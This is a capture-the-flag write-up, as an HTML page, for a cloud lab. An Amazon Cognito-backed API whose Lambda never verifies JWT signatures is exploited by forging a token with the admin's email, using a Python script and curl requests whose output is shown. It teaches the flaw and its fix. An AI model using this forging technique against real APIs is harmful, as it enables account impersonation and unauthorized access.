@@ -1,0 +1,316 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Incognito Travel: JWT forgery against an unverified Cognito API</title>
+  <meta name="description" content="A HackSmarterLabs cloud lab: enumerate a Cognito-authenticated API, discover that the backend Lambda never verifies JWT signatures, forge a token with the admin's email, and capture the flag.">
+  <link rel="stylesheet" href="https://fonts.googleapis.com/css2?family=Cormorant+Garamond:ital,wght@0,400;0,600;1,400&family=JetBrains+Mono:wght@400;500;600;700&family=Source+Sans+3:wght@400;500;600;700&display=swap">
+  <link rel="stylesheet" href="../assets/style.css">
+</head>
+<body>
+<header class="page-header">
+  <span class="ph-title">Incognito Travel</span>
+  <div class="ph-badges">
+    <span class="ph-badge ph-badge-outline">Easy</span>
+    <span class="ph-badge ph-badge-fill">Cloud / AWS</span>
+  </div>
+</header>
+<div class="page">
+
+  <div class="eyebrow"><a href="../index.html">&larr; Writeups</a> &middot; HackSmarterLabs</div>
+  <h1>Incognito Travel: JWT forgery against an unverified Cognito API</h1>
+  <p class="dek">A travel booking app delegates authentication to Amazon Cognito but its backend Lambda never actually verifies the JWT signature. Craft a token with the admin's email address and the API hands over the admin profile along with the flag.</p>
+
+  <div class="meta-row">
+    <span class="pill">Lab: Incognito Travel (Easy)</span>
+    <span class="pill">Category: Cloud / AWS</span>
+    <span class="pill">Tools: curl, Python</span>
+    <span class="pill">Platform: AWS (Cognito + Lambda + API Gateway + S3)</span>
+  </div>
+
+  <div class="brief">
+    <p><strong>The setup:</strong> No VPN required. The only starting point is a public S3-hosted web app at a known URL. The goal is to access the admin account (<code>cory@hacksmarter.hsm</code>) and retrieve the flag displayed in their profile dashboard.</p>
+  </div>
+
+  <div class="attack-chain">
+    <div class="ac-label">Attack Chain</div>
+    <div class="ac-nodes">
+      <div class="ac-node">
+        <div class="ac-circle">1</div>
+        <div class="ac-title">Recon</div>
+        <div class="ac-sub">page source / config</div>
+      </div>
+      <div class="ac-node">
+        <div class="ac-circle">2</div>
+        <div class="ac-title">Register</div>
+        <div class="ac-sub">test account</div>
+      </div>
+      <div class="ac-node">
+        <div class="ac-circle">3</div>
+        <div class="ac-title">Map API</div>
+        <div class="ac-sub">flag gated by role</div>
+      </div>
+      <div class="ac-node">
+        <div class="ac-circle">4</div>
+        <div class="ac-title">Probe JWT</div>
+        <div class="ac-sub">no sig check</div>
+      </div>
+      <div class="ac-node">
+        <div class="ac-circle">5</div>
+        <div class="ac-title">Forge Token</div>
+        <div class="ac-sub">email=cory</div>
+      </div>
+      <div class="ac-node">
+        <div class="ac-circle">6</div>
+        <div class="ac-title">Flag</div>
+        <div class="ac-sub">admin profile</div>
+      </div>
+    </div>
+  </div>
+
+  <section>
+    <h2 class="section-title">Background, In Plain Terms</h2>
+    <div class="skills">
+      <div class="skill">
+        <div class="skill-title">JSON Web Tokens (JWT)</div>
+        <p>A JWT is three base64url-encoded segments separated by dots: a header naming the algorithm, a payload containing claims like the user's email and expiry time, and a signature the issuer creates using a private key. The header and payload are plain JSON and can be read by anyone. The signature is what makes them trustworthy: a verifier who holds the matching public key can confirm that neither the header nor the payload has been tampered with since the token was issued.</p>
+      </div>
+      <div class="skill">
+        <div class="skill-title">Amazon Cognito User Pools</div>
+        <p>Cognito User Pools handle registration, login, and token issuance for a web or mobile app. When a user authenticates, Cognito issues two JWTs: an ID token (identity claims like email, name, and custom attributes) and an access token (permission scopes). Both are signed with a Cognito-managed RSA key. The public keys are published at a well-known JWKS endpoint so relying parties can verify signatures without calling Cognito on every request.</p>
+      </div>
+      <div class="skill">
+        <div class="skill-title">JWT Signature Verification</div>
+        <p>When a backend service receives a JWT it must verify the signature before trusting any claim in the payload. The steps are: fetch the public key matching the <code>kid</code> in the header, re-compute the expected signature over the header and payload, and compare it to the signature in the token. Skipping this step means the backend accepts any base64-encoded JSON as a valid identity claim. An attacker who knows the email of a privileged account can craft a token that names that account and the backend has no way to distinguish it from a legitimately issued one.</p>
+      </div>
+    </div>
+  </section>
+
+  <section>
+    <h2 class="section-title">The Investigation</h2>
+    <div class="steps">
+
+      <div class="step">
+        <div class="step-num">1</div>
+        <div class="step-body">
+          <div class="step-title">Inspect the page source for configuration</div>
+          <p>The lab provides only the app URL. Opening it in a browser shows a travel booking dashboard with a login modal. Viewing the page source reveals the client-side configuration embedded in a script block near the bottom of the page.</p>
+          <pre><code>curl -s http://incognito-travel-frontend-342831714604.s3-website-us-east-1.amazonaws.com \
+  | grep -E "COGNITO_CONFIG|API_URL|cory"
+
+<span class="cs">const COGNITO_CONFIG = { userPoolId: 'us-east-1_PhrNIsXRF', clientId: 'ha7hafo01hibvpgu4cl8amoft' };
+const API_URL = 'https://8rpc9elor8.execute-api.us-east-1.amazonaws.com';
+&lt;!-- About: Managed by Cory, cory@hacksmarter.hsm --&gt;</span></code></pre>
+          <p>Three pieces of information from the source: the Cognito User Pool ID, the app client ID, and the admin's email address buried in an HTML comment in the About section. The API_URL has no stage prefix, so the endpoints sit directly at the root path.</p>
+          <div class="notebook">
+            <span class="tag">Why this matters</span>
+            <p>The admin's email in an HTML comment is exactly the kind of information developers leave in source that never makes it into a threat model. The Cognito config is intentionally public (the browser needs it to authenticate), but the email comment hands an attacker their target identity before they have made a single API call.</p>
+          </div>
+        </div>
+      </div>
+
+      <div class="step">
+        <div class="step-num">2</div>
+        <div class="step-body">
+          <div class="step-title">Register a test account and log in</div>
+          <p>The app's register endpoint accepts an email and password and creates a Cognito user pool account. Registration succeeds without any email verification step.</p>
+          <pre><code>API="https://8rpc9elor8.execute-api.us-east-1.amazonaws.com"
+
+curl -s -X POST "${API}/register" \
+  -H "Content-Type: application/json" \
+  -d '{"email":"testuser@mailinator.com","password":"Test@1234567"}'
+
+<span class="cs">{"message":"Registration Successful."}</span>
+
+curl -s -X POST "${API}/login" \
+  -H "Content-Type: application/json" \
+  -d '{"email":"testuser@mailinator.com","password":"Test@1234567"}'
+
+<span class="cs">{
+  "message": "Login Successful",
+  "tokens": {
+    "id_token": "eyJraWQiOiJwd0c1Rncr...",
+    "access_token": "eyJraWQiOiJwd0c1Rncr..."
+  }
+}</span></code></pre>
+          <p>The login response returns a Cognito ID token and access token. The ID token is what the app stores in <code>localStorage</code> and sends in every subsequent API call as a Bearer token.</p>
+        </div>
+      </div>
+
+      <div class="step">
+        <div class="step-num">3</div>
+        <div class="step-body">
+          <div class="step-title">Map the API and understand what gates the flag</div>
+          <p>Four endpoints are exposed: <code>/register</code>, <code>/login</code>, <code>/profile</code> (GET, authenticated), and <code>/update-profile</code> (POST, authenticated). The profile endpoint returns the user's data.</p>
+          <pre><code>curl -s "${API}/profile" \
+  -H "Authorization: Bearer ${ID_TOKEN}"
+
+<span class="cs">{
+  "profile": {
+    "email": "testuser@mailinator.com",
+    "name": "Guest Explorer",
+    "role": "user",
+    "trips": []
+  }
+}</span></code></pre>
+          <p>No flag. The admin's profile is the target. The flag only appears when <code>role</code> is <code>admin</code>. The <code>/update-profile</code> endpoint accepts a <code>name</code> field but returns <code>"Profile updated successfully (Mock)"</code> and changes nothing. Injecting extra fields (<code>role</code>, <code>custom:role</code>) into the update body has no effect either.</p>
+          <p>Attempting to set <code>custom:role</code> directly via the Cognito API returns <code>NotAuthorizedException: A client attempted to write unauthorized attribute</code>. The role is not stored in Cognito at all; a separate Lambda check determines it from the email in the token claims.</p>
+          <div class="notebook">
+            <span class="tag">The key observation</span>
+            <p>The Lambda uses the <code>email</code> claim from the JWT to decide whether the caller is an admin. That means privilege escalation is not about changing a database entry or a Cognito attribute. It is about controlling what email appears in the token the Lambda receives.</p>
+          </div>
+        </div>
+      </div>
+
+      <div class="step">
+        <div class="step-num">4</div>
+        <div class="step-body">
+          <div class="step-title">Probe JWT signature validation</div>
+          <p>Craft a structurally valid but entirely unsigned JWT with a known email payload and send it to the profile endpoint. If the Lambda verifies signatures, it will reject the token. If it only decodes the payload, it will return a profile.</p>
+          <pre><code>python3 &lt;&lt; 'EOF'
+import base64, json
+
+def b64url(d):
+    return base64.urlsafe_b64encode(
+        (d if isinstance(d, bytes) else d.encode())
+    ).rstrip(b'=').decode()
+
+header  = {"kid": "test", "alg": "RS256"}
+payload = {"sub": "test", "email": "test@test.com", "exp": 10000000}
+
+jwt = f"{b64url(json.dumps(header))}.{b64url(json.dumps(payload))}.fake"
+print(jwt)
+EOF
+
+<span class="cb">eyJraWQiOiAidGVzdCIsICJhbGciOiAiUlMyNTYifQ.eyJzdWIiOiAidGVzdCIsICJlbWFpbCI6ICJ0ZXN0QHRlc3QuY29tIiwgImV4cCI6IDEwMDAwMDAwfQ.fake</span></code></pre>
+          <pre><code>curl -s "${API}/profile" \
+  -H "Authorization: Bearer ${CRAFTED_JWT}"
+
+<span class="cs">{
+  "profile": {
+    "email": "test@test.com",
+    "name": "Guest Explorer",
+    "role": "user",
+    "trips": []
+  }
+}</span></code></pre>
+          <p>The Lambda returned a profile for <code>test@test.com</code> from a JWT with a literal signature of <code>"fake"</code>. Signature verification is completely absent. The Lambda base64-decodes the payload and trusts whatever claims are in it.</p>
+          <div class="notebook">
+            <span class="tag">Why this works</span>
+            <p>Cognito's JWKS endpoint at <code>https://cognito-idp.us-east-1.amazonaws.com/{userPoolId}/.well-known/jwks.json</code> publishes the public keys to verify its tokens. If the Lambda developer used a JWT decode library but forgot to call the verify step, or used a library that silently skips verification without explicit configuration, the check never happens. The token looks like JSON, parses fine, and the email claim is used directly.</p>
+          </div>
+        </div>
+      </div>
+
+      <div class="step">
+        <div class="step-num">5</div>
+        <div class="step-body">
+          <div class="step-title">Forge a JWT claiming the admin's email</div>
+          <p>With signature verification confirmed absent, build a token with <code>cory@hacksmarter.hsm</code> as the email claim. Including the real Cognito issuer and audience makes the payload look plausible, but those fields are never verified either.</p>
+          <pre><code>python3 &lt;&lt; 'EOF'
+import base64, json
+
+def b64url(d):
+    return base64.urlsafe_b64encode(
+        (d if isinstance(d, bytes) else d.encode())
+    ).rstrip(b'=').decode()
+
+header = {"kid": "forge", "alg": "RS256"}
+payload = {
+    "sub": "00000000-0000-0000-0000-000000000000",
+    "email": "cory@hacksmarter.hsm",
+    "exp": 9999999999,
+    "iat": 1700000000,
+    "token_use": "id",
+    "iss": "https://cognito-idp.us-east-1.amazonaws.com/us-east-1_PhrNIsXRF",
+    "aud": "ha7hafo01hibvpgu4cl8amoft"
+}
+sig = "forged"
+
+jwt = f"{b64url(json.dumps(header))}.{b64url(json.dumps(payload))}.{b64url(sig)}"
+print(jwt)
+EOF</code></pre>
+        </div>
+      </div>
+
+      <div class="step">
+        <div class="step-num">6</div>
+        <div class="step-body">
+          <div class="step-title">Retrieve the admin profile and capture the flag</div>
+          <p>Send the forged token to the profile endpoint.</p>
+          <pre><code>curl -s "${API}/profile" \
+  -H "Authorization: Bearer ${FORGED_JWT}"
+
+<span class="cs">{
+  "profile": {
+    "email": "cory@hacksmarter.hsm",
+    "name": "Cory (Admin)",
+    "role": "admin",
+    "trips": ["Moon Safari","Deep Sea Exploration"],
+    "flag": "HSM{C0gnit0_Em4il_N0rmaliz4ti0n_FTW}"
+  }
+}</span></code></pre>
+          <p>The Lambda trusted the forged token, looked up the admin's profile by email, and returned the full entry including the flag.</p>
+          <p><strong>Flag:</strong> <code>HSM{C0gnit0_Em4il_N0rmaliz4ti0n_FTW}</code></p>
+        </div>
+      </div>
+
+    </div>
+  </section>
+
+  <section>
+    <h2 class="section-title">Takeaways</h2>
+    <div class="takeaways">
+      <div class="takeaway">
+        <div class="takeaway-num">1</div>
+        <div class="takeaway-body">
+          <div class="takeaway-title">JWT decode is not JWT verify</div>
+          <p>Most JWT libraries offer two distinct functions: one that decodes the payload without checking the signature (useful for logging, debugging, non-sensitive reads) and one that verifies before decoding. Using the wrong one is an easy mistake that completely breaks the security model of token-based auth.</p>
+        </div>
+      </div>
+      <div class="takeaway">
+        <div class="takeaway-num">2</div>
+        <div class="takeaway-body">
+          <div class="takeaway-title">Cognito provides the keys but does not enforce their use</div>
+          <p>Cognito does its job: it signs every token it issues with a well-managed RSA key and publishes the public keys at a standard JWKS endpoint. The vulnerability is entirely in the Lambda that consumed the token without calling the verify step. Cognito as a service is not at fault here.</p>
+        </div>
+      </div>
+      <div class="takeaway">
+        <div class="takeaway-num">3</div>
+        <div class="takeaway-body">
+          <div class="takeaway-title">The right fix is one library call away</div>
+          <p>Python's <code>python-jose</code> or <code>PyJWT</code> libraries verify a Cognito JWT in a few lines: fetch the JWKS, find the key matching the token's <code>kid</code>, call <code>decode(token, key, algorithms=["RS256"], audience="...")</code>. The library raises an exception for any tampered or unsigned token, and no claim in the payload is accessible until verification passes.</p>
+        </div>
+      </div>
+      <div class="takeaway">
+        <div class="takeaway-num">4</div>
+        <div class="takeaway-body">
+          <div class="takeaway-title">Role checks based on JWT claims need verified tokens</div>
+          <p>Deciding whether a user is an admin by reading a claim from an unverified token is equivalent to asking a stranger "are you an admin?" and accepting their answer. If the role check is on the backend, the backend must own the verification step. If the role is determined by an email string in the payload, that string is only as trustworthy as the signature protecting it.</p>
+        </div>
+      </div>
+      <div class="takeaway">
+        <div class="takeaway-num">5</div>
+        <div class="takeaway-body">
+          <div class="takeaway-title">Admin email addresses in HTML comments are threat model data</div>
+          <p>The admin's email in the About section comment was not strictly necessary to find the vulnerability, but it eliminated any guesswork about what claim value to forge. Comments, metadata, and About pages in deployed apps are part of the attack surface. If the information could help an attacker, it should not be there.</p>
+        </div>
+      </div>
+      <div class="takeaway">
+        <div class="takeaway-num">6</div>
+        <div class="takeaway-body">
+          <div class="takeaway-title">Serverless does not mean stateless from an attacker's perspective</div>
+          <p>Lambda functions are ephemeral but they still receive and trust input from the network. The fact that there is no persistent server process does not reduce the need for input validation. Every Lambda handler that processes a JWT should treat verification as a mandatory first step before reading any claim.</p>
+        </div>
+      </div>
+    </div>
+  </section>
+
+  <footer class="page-footer">
+    <p>HackSmarterLabs &middot; Incognito Travel &middot; Writeup by <a href="../index.html">kali-mx</a></p>
+  </footer>
+
+</div>
+</body>
+</html>
